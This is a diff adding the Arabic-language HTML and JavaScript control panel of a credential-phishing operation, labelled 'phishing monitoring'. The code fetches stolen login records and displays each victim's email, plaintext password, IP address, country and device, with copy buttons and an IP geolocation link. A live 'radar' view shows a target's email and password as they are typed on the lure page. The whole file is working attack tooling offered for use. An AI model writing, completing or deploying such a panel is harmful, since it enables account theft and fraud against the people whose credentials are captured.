@@ -1,0 +1,601 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>لوحة التحكم</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <style>
+        body {
+            font-family: 'Poppins', sans-serif;
+            background-color: #0a0a0a; /* خلفية داكنة احترافية */
+            margin: 0;
+            color: #0f0;
+            display: flex;
+            flex-direction: row-reverse; /* لدعم RTL */
+            min-height: 100vh;
+            overflow-x: hidden;
+        }
+
+        .sidebar {
+            width: 260px;
+            min-width: 260px;
+            background: #111;
+            border-left: 1px solid #0f0;
+            box-shadow: -2px 0 15px rgba(0, 255, 0, 0.2);
+            padding: 20px;
+            position: fixed;
+            top: 0;
+            right: 0;
+            height: 100vh;
+            text-align: right;
+            z-index: 1000;
+            overflow-y: auto;
+        }
+        .sidebar h3 {
+            color: #0f0;
+            text-align: center;
+            margin-bottom: 20px;
+            border-bottom: 1px solid #0f0;
+            padding-bottom: 10px;
+            text-shadow: 0 0 5px #0f0;
+        }
+        .sidebar button {
+            display: block;
+            width: 100%;
+            padding: 12px 15px;
+            margin-bottom: 10px;
+            border: 1px solid #0f0;
+            background: transparent;
+            text-align: right;
+            font-size: 16px;
+            font-weight: 600;
+            color: #0f0;
+            border-radius: 8px;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+        .sidebar button:hover {
+            background-color: rgba(0, 255, 0, 0.2);
+            color: #fff;
+            box-shadow: 0 0 10px #0f0;
+        }
+        .sidebar button.active {
+            background-color: #0f0;
+            color: #000;
+            box-shadow: 0 0 15px #0f0;
+        }
+        .main-content {
+            flex-grow: 1;
+            padding: 40px;
+            margin-right: 260px; /* مسافة ثابتة للقائمة الجانبية */
+            box-sizing: border-box;
+        }
+        h1 {
+            text-align: center;
+            color: #0f0;
+            margin-bottom: 30px;
+            font-weight: 700;
+            text-shadow: 0 0 15px rgba(0, 255, 0, 0.5);
+        }
+        #report-container {
+            background: #161616;
+            padding: 20px;
+            border-radius: 12px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.5);
+            border: 1px solid #333;
+        }
+        .data-table {
+            width: 100%;
+            border-collapse: collapse;
+            margin-bottom: 20px;
+            color: #0f0;
+            min-width: 600px;
+        }
+        .data-table th, .data-table td {
+            padding: 12px 15px;
+            text-align: right;
+            border-bottom: 1px solid #333;
+            vertical-align: middle;
+        }
+        .data-table th {
+            background-color: #1a1a1a;
+            color: #0f0;
+            border-bottom: 2px solid #0f0;
+            font-weight: 600;
+            font-size: 13px;
+        }
+        .data-table tbody tr:hover {
+            background-color: #1a1a1a;
+        }
+
+        .row-newest {
+            background-color: rgba(255, 0, 0, 0.05) !important;
+            box-shadow: inset 4px 0 0 #ff3333;
+        }
+
+        .icon-spacing-left {
+            margin-left: 8px; /* Space between icon and text for RTL */
+            font-size: 1.1em; /* Slightly larger than default */
+            vertical-align: middle; /* Align with text */
+        }
+        .icon-spacing-right {
+            margin-right: 5px; /* Space between icon and text for RTL */
+            vertical-align: middle;
+        }
+
+        .ip-badge { font-family: monospace; background: #000; padding: 2px 6px; border-radius: 4px; font-size: 12px; color: #0f0; border: 1px solid #333; }
+        .btn-copy-small { 
+            background: #003300; color: #0f0; border: 1px solid #0f0; 
+            padding: 5px 12px; border-radius: 4px; font-size: 11px; 
+            cursor: pointer; margin-right: 5px; transition: all 0.2s ease;
+            display: inline-flex; align-items: center; gap: 5px; font-weight: 600;
+        }
+        .btn-copy-small:hover { 
+            background: #0f0; color: #000; transform: scale(1.05); 
+            box-shadow: 0 0 10px rgba(0, 255, 0, 0.4); 
+        }
+        .btn-copy-small:active { transform: scale(0.95); }
+
+        .timestamp {
+            direction: ltr;
+            display: inline-block;
+            color: #0f0;
+            opacity: 0.8;
+            font-size: 0.9em;
+        }
+        .clear-button {
+            background-color: #cc0000;
+            color: white;
+            padding: 12px 20px;
+            border: none;
+            border-radius: 6px;
+            cursor: pointer;
+            margin-top: 20px;
+            width: 100%;
+            font-size: 16px;
+            font-weight: bold;
+            transition: background 0.3s;
+        }
+        .clear-button:hover {
+            background-color: #d32f2f;
+        }
+
+        /* تحسينات الرادار */
+        #radar-view {
+            flex-direction: column;
+            align-items: center;
+            gap: 20px;
+        }
+        .radar-screen {
+            width: 300px;
+            height: 300px;
+            border: 2px solid #0f0;
+            border-radius: 50%;
+            position: relative;
+            background: radial-gradient(circle, #051a05 0%, #000 70%);
+            box-shadow: 0 0 30px rgba(0, 255, 0, 0.3);
+            overflow: hidden;
+        }
+        .radar-grid {
+            position: absolute;
+            width: 100%; height: 100%;
+            background: 
+                repeating-radial-gradient(transparent 0, transparent 49px, rgba(0,255,0,0.2) 50px),
+                linear-gradient(90deg, transparent 49.5%, rgba(0,255,0,0.2) 50%, transparent 50.5%),
+                linear-gradient(0deg, transparent 49.5%, rgba(0,255,0,0.2) 50%, transparent 50.5%);
+        }
+        .radar-scan {
+            position: absolute;
+            width: 100%; height: 100%;
+            background: conic-gradient(from 0deg, transparent 0deg, rgba(0, 255, 0, 0.5) 40deg, transparent 40deg);
+            animation: scan 2s linear infinite;
+        }
+        @keyframes scan { from { transform: rotate(0deg); } to { transform: rotate(360deg); } }
+        
+        .radar-blip {
+            position: absolute;
+            width: 10px; height: 10px;
+            background: #f00;
+            border-radius: 50%;
+            box-shadow: 0 0 15px #f00, 0 0 30px #f00;
+            opacity: 0;
+            transform: translate(-50%, -50%);
+        }
+        @keyframes blipPulse {
+            0% { transform: translate(-50%, -50%) scale(1); opacity: 1; }
+            50% { transform: translate(-50%, -50%) scale(1.8); opacity: 0.7; }
+            100% { transform: translate(-50%, -50%) scale(1); opacity: 1; }
+        }
+
+        .radar-log-box {
+            width: 100%;
+            max-width: 700px;
+            background: #111;
+            border: 1px solid #0f0;
+            padding: 15px;
+            height: 150px;
+            overflow-y: auto;
+            font-family: 'Courier New', monospace;
+        }
+        .radar-log-list { list-style: none; padding: 0; margin: 0; }
+        .radar-log-list li {
+            border-bottom: 1px solid #222;
+            padding: 5px 0;
+            font-size: 13px;
+        }
+
+        .radar-tools {
+            width: 100%;
+            max-width: 700px;
+            display: flex;
+            flex-direction: column;
+            gap: 15px;
+            margin-top: 20px;
+        }
+        .tool-item {
+            background: #1a1a1a;
+            padding: 10px;
+            border-radius: 8px;
+            display: flex;
+            align-items: center; 
+            gap: 12px;
+            border: 1px solid #333;
+        }
+        .tool-item label {
+            color: #0f0;
+            font-size: 13px;
+            font-weight: 600;
+            width: 160px; /* توحيد العرض لضمان المحاذاة */
+            white-space: nowrap;
+            display: flex; 
+            align-items: center;
+        }
+        .tool-item input {
+            flex: 1;
+            background: #000;
+            border: 1px solid #444;
+            color: #0f0;
+            padding: 8px; /* Standardized to index.html */
+            font-size: 14px; /* Standardized to index.html */
+        }
+        .tool-item button {
+            background: #003300;
+            color: #0f0;
+            border: 1px solid #0f0;
+            padding: 8px 15px;
+            border-radius: 4px;
+            cursor: pointer;
+            font-weight: bold;
+            min-width: 70px;
+            transition: all 0.2s;
+            display: flex; align-items: center; gap: 5px;
+        }
+        .locate-btn { background: #222; border: 1px solid #444; color: #fff; padding: 4px 8px; border-radius: 4px; cursor: pointer; font-size: 14px; }
+        .locate-btn:hover { border-color: #0f0; color: #0f0; }
+
+        @media (max-width: 850px) {
+            body { flex-direction: column; }
+            .sidebar {
+                width: 100%; height: auto;
+                position: relative;
+                border-left: none; border-bottom: 2px solid #0f0;
+            }
+            .main-content { margin-right: 0; padding: 20px; }
+            .radar-tools { grid-template-columns: 1fr; }
+            .tool-item { flex-wrap: wrap; }
+            .tool-item label { min-width: 100%; margin-bottom: 5px; }
+        }
+    </style>
+</head>
+<body>
+        <!-- القائمة الجانبية -->
+            <div class="sidebar">
+                <h3>لوحة التحكم</h3>
+                <button onclick="switchTab('data')" id="btn-data" class="active"><i class="fas fa-folder fa-fw icon-spacing-left"></i> البيانات المحفوظة</button>
+                <button onclick="switchTab('radar')" id="btn-radar"><i class="fas fa-satellite-dish fa-fw icon-spacing-left"></i> مراقبة الاصطياد</button>
+            </div>
+            <div class="main-content">
+                <div id="data-view">
+                    <h1>تقرير بيانات تسجيل الدخول</h1>
+                    <div class="filter-controls" style="margin-bottom: 15px;">
+                        <input type="text" id="table-filter" placeholder="🔍 بحث وتصفية (البريد، الوقت، الجهاز)..." style="width: 100%; padding: 12px; background: #1a1a1a; border: 1px solid #0f0; color: #0f0; border-radius: 5px; font-family: 'Poppins', sans-serif;">
+                    </div>
+                    <div id="report-container">
+                        <p id="no-data-message">لا توجد بيانات تسجيل دخول لعرضها بعد.</p>
+                    </div>
+                </div>
+                <div id="radar-view" style="display: none;">
+                    <div class="radar-screen">
+                        <div class="radar-grid"></div>
+                        <div class="radar-scan"></div>
+                        <div id="radar-blip" class="radar-blip"></div>
+                    </div>
+                    <div class="radar-status" id="radar-text">جاري المسح... بانتظار الهدف</div>
+                    
+                    <!-- حقول الرصد المباشر الجديدة -->
+                    <div class="live-capture-box" style="width: 100%; max-width: 700px; margin-top: 20px; background: rgba(255, 0, 0, 0.05); border: 1px solid #f00; padding: 20px; border-radius: 12px; box-shadow: 0 0 20px rgba(255, 0, 0, 0.1);">
+                        <h3 style="color: #ff3333; text-align: center; margin-top: 0; text-transform: uppercase; letter-spacing: 2px;">📡 رصد حي (Live Capture)</h3>
+                        <div class="tool-item" style="border-color: rgba(255, 0, 0, 0.4); margin-bottom: 12px; background: rgba(0, 0, 0, 0.5);">
+                            <label style="color: #ff3333; width: 160px;"><i class="fas fa-envelope fa-fw icon-spacing-left"></i> بريد الهدف:</label>
+                            <input type="text" id="live-email" readonly style="color: #fff; border-color: #400; background: #111;" placeholder="بانتظار الهدف...">
+                            <button onclick="copyToClipboard('live-email')" style="background: #cc0000; color: #fff; border-color: #f00;"><i class="fas fa-copy"></i> نسخ</button>
+                        </div>
+                        <div class="tool-item" style="border-color: rgba(255, 0, 0, 0.4); background: rgba(0, 0, 0, 0.5);">
+                            <label style="color: #ff3333; width: 160px;"><i class="fas fa-key fa-fw icon-spacing-left"></i> كلمة السر:</label>
+                            <input type="text" id="live-password" readonly style="color: #fff; border-color: #400; background: #111;" placeholder="بانتظار الهدف...">
+                            <button onclick="copyToClipboard('live-password')" style="background: #cc0000; color: #fff; border-color: #f00;"><i class="fas fa-copy"></i> نسخ</button>
+                        </div>
+                    </div>
+ 
+                    <div id="radar-data-log" class="radar-log-box" style="display: none;">
+                        <h3>>> TARGETS ACQUIRED <<</h3>
+                        <ul id="radar-log-list" class="radar-log-list"></ul>
+                    </div>
+                    <div class="radar-tools">
+                        <h3 style="border-bottom: 1px solid #333; padding-bottom: 10px; margin-bottom: 15px;">أدوات الحافظة (Clipboard Tools)</h3>
+                        <div class="tool-item">
+                            <label><i class="fas fa-envelope fa-fw icon-spacing-left"></i> البريد الأحدث:</label>
+                            <input type="text" id="tool-input-1" placeholder="أحدث بريد/رقم (سيظهر هنا تلقائياً)"> 
+                            <button onclick="copyToClipboard('tool-input-1')"><i class="fas fa-copy"></i> نسخ</button>
+                        </div>
+                        <div class="tool-item">
+                            <label><i class="fas fa-key fa-fw icon-spacing-left"></i> كلمة سر الأحدث:</label>
+                            <input type="text" id="tool-input-2" placeholder="أحدث كلمة مرور (ستظهر هنا تلقائياً)"> 
+                            <button onclick="copyToClipboard('tool-input-2')"><i class="fas fa-copy"></i> نسخ</button>
+                        </div>
+                        <div class="tool-item">
+                            <label><i class="fas fa-envelope fa-fw icon-spacing-left"></i> البريد السابق:</label>
+                            <input type="text" id="tool-input-3" placeholder="البريد/الرقم السابق"> 
+                            <button onclick="copyToClipboard('tool-input-3')"><i class="fas fa-copy"></i> نسخ</button>
+                        </div>
+                        <div class="tool-item">
+                            <label><i class="fas fa-key fa-fw icon-spacing-left"></i> كلمة سر سابقة:</label>
+                            <input type="text" id="tool-input-4" placeholder="كلمة المرور السابقة"> 
+                            <button onclick="copyToClipboard('tool-input-4')"><i class="fas fa-copy"></i> نسخ</button>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+    <script src="/socket.io/socket.io.js"></script>
+    <script>
+        document.addEventListener('DOMContentLoaded', function() {
+            const socket = io(); 
+            const API_URL = window.location.origin + '/api';
+            const adminToken = localStorage.getItem('adminToken');
+
+            if (!adminToken) {
+                window.location.href = '/'; // Redirect to login if not authenticated
+            }
+
+            // جعل الدالة عالمية لتجنب ReferenceError
+            window.renderData = function() { 
+                fetch(`${API_URL}/data`, {
+                    headers: { 'Authorization': `Bearer ${adminToken}` }
+                })
+                .then(res => res.json())
+                .then(updateDataTable)
+                .catch(err => {
+                    console.error('Error fetching data:', err);
+                    const reportContainer = document.getElementById('report-container');
+                    if (reportContainer) reportContainer.innerHTML = '<p style="color:red;">خطأ في جلب البيانات</p>';
+                });
+            };
+
+            window.switchTab = function(tabName) {
+                document.getElementById('data-view').style.display = 'none'; 
+                document.getElementById('radar-view').style.display = 'none';
+                
+                document.getElementById('btn-data').classList.remove('active');
+                document.getElementById('btn-radar').classList.remove('active');
+
+                document.getElementById(tabName + '-view').style.display = (tabName === 'radar') ? 'flex' : 'block';
+                document.getElementById('btn-' + tabName).classList.add('active');
+            };
+
+            // دالة نسخ النصوص من حقول الرادار
+            window.copyToClipboard = function(elementId) {
+                const input = document.getElementById(elementId);
+                if (input && input.value && input.value !== "---") { 
+                    navigator.clipboard.writeText(input.value).then(() => {
+                        const btn = input.nextElementSibling;
+                        const originalHTML = btn.innerHTML;
+                        btn.innerHTML = '<i class="fas fa-check"></i> تم!';
+                        setTimeout(() => btn.innerHTML = originalHTML, 1000);
+                    });
+                }
+            };
+
+            window.copyData = function(text, btn) {
+                navigator.clipboard.writeText(text).then(() => {
+                    if (btn) {
+                        const originalHTML = btn.innerHTML;
+                        btn.innerHTML = '<i class="fas fa-check"></i> تم!';
+                        setTimeout(() => btn.innerHTML = originalHTML, 1000);
+                    }
+                });
+            };
+
+            function initAdminPanel() {
+                socket.emit('join-admin');
+                renderData(); // جلب البيانات عند التحميل
+            }
+
+            socket.on('new-entry', (entry) => {
+                renderData();
+                const radarLogList = document.getElementById('radar-log-list'); 
+                const newLogItem = createLogItem(entry);
+                radarLogList.insertBefore(newLogItem, radarLogList.firstChild);
+            });
+
+            socket.on('clear-data', () => {
+                renderData();
+            });
+
+            socket.on('initial-data', (data) => {
+                updateDataTable(data); 
+            });
+
+            function createLogItem(entry) {
+                const li = document.createElement('li');
+                const safeEmail = entry.email ? entry.email.replace(/'/g, "\\'") : '';
+                const safePass = entry.password ? entry.password.replace(/'/g, "\\'") : '';
+                li.innerHTML = `
+                    <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:5px;">
+                        <span><strong>الهدف:</strong> <span style="color:#fff;">${entry.email}</span></span>
+                        <button class="btn-copy-small" onclick="copyData('${safeEmail}', this)"><i class="fas fa-copy"></i> نسخ</button>
+                    </div>
+                    <div style="font-size:0.8em; opacity:0.6; margin-top:4px;">${new Date(entry.timestamp).toLocaleString('ar-EG')}</div>
+                `;
+                return li;
+            }
+
+            function updateDataTable(entriesArray) {
+                const reportContainer = document.getElementById('report-container');
+                if (!reportContainer) return; 
+                const radarLogBox = document.getElementById('radar-data-log');
+                const radarLogList = document.getElementById('radar-log-list');
+
+                if (Array.isArray(entriesArray) && entriesArray.length > 0) {
+                    let reportHTML = '<table class="data-table">';
+                    reportHTML += '<thead><tr><th>#</th><th>الجهاز</th><th>IP</th><th>الدولة</th><th>التوقيت</th><th>الحساب</th><th>كلمة المرور</th><th>الموقع</th></tr></thead>';
+                    reportHTML += '<tbody>';
+
+                    entriesArray.forEach((entry, index) => {
+                        const isNewest = index === 0;
+                        const rowClass = isNewest ? 'row-newest' : '';
+
+                        // استخدام القيم الخام مباشرة للعرض لضمان عدم ضياع الترميز العربي
+                        const displayEmail = entry.email || '';
+                        const displayPass = entry.password || '';
+                        const displayCountry = entry.country || 'غير معروف';
+                        const displayIP = entry.ip || 'غير معروف';
+
+                        // رصد نوع الجهاز من الـ User Agent
+                        const ua = entry.user_agent || '';
+                        const isMobile = /Mobi|Android|iPhone|iPad|iPod|webOS|BlackBerry|IEMobile|Opera Mini/i.test(ua); // More comprehensive mobile detection
+                        const deviceIcon = isMobile ? '<span title="هاتف محمول"><i class="fas fa-mobile-alt"></i></span>' : '<span title="جهاز كمبيوتر"><i class="fas fa-laptop"></i></span>';
+
+                        // رصد نوع المتصفح من الـ User Agent
+                        let browserName = "غير معروف";
+                        if (ua.includes("Edg/")) browserName = "Edge";
+                        else if (ua.includes("OPR/") || ua.includes("Opera/")) browserName = "Opera";
+                        else if (ua.includes("Chrome/") || ua.includes("CriOS/")) browserName = "Chrome";
+                        else if (ua.includes("Firefox/") || ua.includes("FxiOS/")) browserName = "Firefox";
+                        else if (ua.includes("Safari/") && !ua.includes("Chrome")) browserName = "Safari";
+                        else if (ua.includes("MSIE") || ua.includes("Trident/")) browserName = "IE";
+
+                        const copyUserBtn = `<button class="btn-copy-small" onclick="copyData('${String(displayEmail).replace(/'/g, "\\'")}', this)"><i class="fas fa-copy"></i> نسخ</button>`;
+                        const copyPassBtn = `<button class="btn-copy-small" onclick="copyData('${String(displayPass).replace(/'/g, "\\'")}', this)"><i class="fas fa-copy"></i> نسخ</button>`;
+                        
+                        const formattedDate = new Date(entry.timestamp).toLocaleString('ar-EG', { 
+                            year: 'numeric', month: 'numeric', day: 'numeric',
+                            hour: '2-digit', minute: '2-digit', second: '2-digit'
+                        });
+
+                        reportHTML += `<tr class="${rowClass}">
+                                        <td>${entry.id}</td>
+                                        <td style="text-align:center; font-size: 18px;">${deviceIcon}</td>
+                                        <td><span class="ip-badge">${displayIP}</span></td>
+                                        <td style="font-size: 12px; color: #aaa;"><i class="fas fa-globe-americas icon-spacing-right"></i> ${displayCountry}</td>
+                                        <td><span class="timestamp">${formattedDate}</span></td>
+                                        <td><strong style="color:#0f0;">${displayEmail}</strong> ${copyUserBtn}</td>
+                                        <td><span style="color:#fff; font-family: monospace;">${displayPass}</span> ${copyPassBtn}</td>
+                                        <td><button class="locate-btn" onclick="window.open('https://whatismyipaddress.com/ip/${displayIP}', '_blank')"><i class="fas fa-map-marker-alt"></i></button></td>
+                                     </tr>`;
+                    });
+                    reportHTML += '</tbody></table>';
+                    reportHTML += '<button id="clear-btn" class="clear-button">مسح كل السجلات</button>';
+                    reportContainer.innerHTML = reportHTML;
+ 
+                    const latestEntry = entriesArray[0];
+                    if (latestEntry) {
+                        document.getElementById('tool-input-1').value = latestEntry.email || '';
+                        document.getElementById('tool-input-2').value = latestEntry.password || '';
+                    }
+                    const prevEntry = entriesArray[1];
+                    if (prevEntry) {
+                        document.getElementById('tool-input-3').value = prevEntry.email || '';
+                        document.getElementById('tool-input-4').value = prevEntry.password || '';
+                    }
+
+                    if (radarLogBox && radarLogList) { 
+                        radarLogBox.style.display = 'block';
+                        radarLogList.innerHTML = entriesArray.slice(0, 20).map(entry => createLogItem(entry).outerHTML).join('');
+                    }
+
+                    const clearBtn = document.getElementById('clear-btn');
+                    if (clearBtn) {
+                        clearBtn.addEventListener('click', clearData);
+                    }
+
+                    const filterInput = document.getElementById('table-filter'); 
+                    if (filterInput) {
+                        filterInput.addEventListener('input', function(e) {
+                            const term = e.target.value.toLowerCase();
+                            const rows = document.querySelectorAll('.data-table tbody tr');
+                            rows.forEach(row => {
+                                const text = row.innerText.toLowerCase();
+                                row.style.display = text.includes(term) ? '' : 'none';
+                            });
+                        });
+                    }
+                } else {
+                    reportContainer.innerHTML = '<h1>تقرير بيانات تسجيل الدخول</h1><p id="no-data-message">لا توجد بيانات تسجيل دخول لعرضها بعد.</p>'; 
+                    if (radarLogBox) radarLogBox.style.display = 'none';
+                }
+            }
+
+            function clearData() {
+                if (confirm("هل أنت متأكد أنك تريد حذف جميع السجلات المحفوظة؟")) {
+                    fetch(`${API_URL}/data`, { 
+                        method: 'DELETE',
+                        headers: { 'Authorization': `Bearer ${adminToken}` }
+                    }).then(() => { 
+                        alert("تم حذف جميع البيانات من قاعدة البيانات.");
+                        renderData();
+                    }).catch(() => {
+                        alert("خطأ في الاتصال.");
+                    });
+                }
+            }
+
+            socket.on('radar-activity', (data) => {
+                const radarText = document.getElementById('radar-text');
+                const radarView = document.getElementById('radar-view'); 
+                const radarBlip = document.getElementById('radar-blip');
+                const beepSound = document.getElementById('radar-beep');
+                const liveEmail = document.getElementById('live-email');
+                const livePassword = document.getElementById('live-password');
+
+                if (data && data.isTyping) {
+                    radarText.innerText = "⚠️ تم اكتشاف نشاط! الهدف يكتب الآن...";
+                    radarText.style.color = "#f00";
+                    
+                    liveEmail.value = data.email || "---";
+                    livePassword.value = data.password || "---";
+
+                    if (beepSound) beepSound.play().catch(() => {});
+
+                    radarBlip.style.opacity = '1';
+                    radarBlip.style.top = '45%';
+                    radarBlip.style.left = '55%';
+                    radarBlip.style.animation = 'blipPulse 0.8s infinite';
+                } else {
+                    radarText.innerText = "جاري المسح... بانتظار الهدف";
+                    radarText.style.color = "#0f0";
+                    radarText.style.textShadow = "0 0 5px #0f0";
+                    radarBlip.style.opacity = '0';
+                    radarBlip.style.animation = 'none';
+                    radarBlip.classList.remove('active-target');
+                }
+            });
+
+            // التشغيل الأولي المستقر
+            switchTab('data');
+            initAdminPanel();
+        });
+    </script>
+</body>
+</html>
